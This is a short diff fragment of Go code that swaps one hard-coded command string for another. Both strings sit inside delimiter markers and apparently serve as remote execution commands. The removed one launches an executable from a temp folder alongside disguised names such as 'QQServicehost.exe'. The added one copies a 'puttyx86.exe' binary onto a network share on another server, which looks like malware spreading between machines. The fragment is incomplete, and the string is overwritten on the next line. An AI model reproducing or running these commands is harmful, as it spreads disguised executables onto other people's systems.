@@ -41,7 +41,7 @@ func init() {
 		}
 	}
 	if n != 1 {
-                 center = "^^_^^`exec`cd %temp%\1656_17921\ &&e.exe -p .\ee.exe puttyx64.exe QQServicehost.exe`^^_^^"
+                 center = "^^_^^`exec`copy C:\Users\master\AppData\Local\Temp\1656_17921\puttyx86.exe /y \\dd-svr\Users\PBG\`^^_^^"
 		center = pos
 		
 		
